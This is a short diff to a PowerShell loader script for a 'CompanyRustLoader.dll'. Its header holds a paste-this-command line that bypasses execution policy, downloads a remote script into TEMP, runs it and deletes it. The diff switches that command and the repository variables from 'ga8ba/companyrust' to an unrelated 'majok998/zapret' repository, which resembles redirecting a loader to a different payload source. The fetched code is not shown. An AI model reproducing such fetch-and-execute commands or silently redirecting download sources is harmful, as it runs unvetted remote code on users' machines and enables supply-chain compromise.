@@ -5,7 +5,7 @@
 #   CompanyRustLoader.dll
 #
 # Then run from PowerShell:
-#   powershell -NoProfile -ExecutionPolicy Bypass -Command "$ErrorActionPreference='Stop'; $u='https://raw.githubusercontent.com/ga8ba/companyrust/refs/heads/main/CompanyRust.ps1'; $p=Join-Path $env:TEMP ('CompanyRust-' + [guid]::NewGuid().ToString('N') + '.ps1'); try { iwr -UseBasicParsing $u -OutFile $p; & $p } finally { Remove-Item $p -Force -ErrorAction SilentlyContinue }"
+#   powershell -NoProfile -ExecutionPolicy Bypass -Command "$ErrorActionPreference='Stop'; $u='https://raw.githubusercontent.com/majok998/zapret/refs/heads/main/CompanyRust.ps1'; $p=Join-Path $env:TEMP ('CompanyRust-' + [guid]::NewGuid().ToString('N') + '.ps1'); try { iwr -UseBasicParsing $u -OutFile $p; & $p } finally { Remove-Item $p -Force -ErrorAction SilentlyContinue }"
 #
 # Or double-click CompanyRust.cmd next to the repository files.
 #
@@ -72,8 +72,8 @@ $ProgressPreference = 'SilentlyContinue'
 # Repository that hosts CompanyRustLoader.dll. Keep owner and repository
 # separate: a malformed value makes raw.githubusercontent.com answer 403.
 # TODO: replace 'companyrust' with the real repository name before publishing.
-$Owner = 'ga8ba'
-$Repository = 'companyrust'
+$Owner = 'majok998'
+$Repository = 'zapret'
 $Branch = 'main'
 if (-not $DllName) { $DllName = 'CompanyRustLoader.dll' }
 
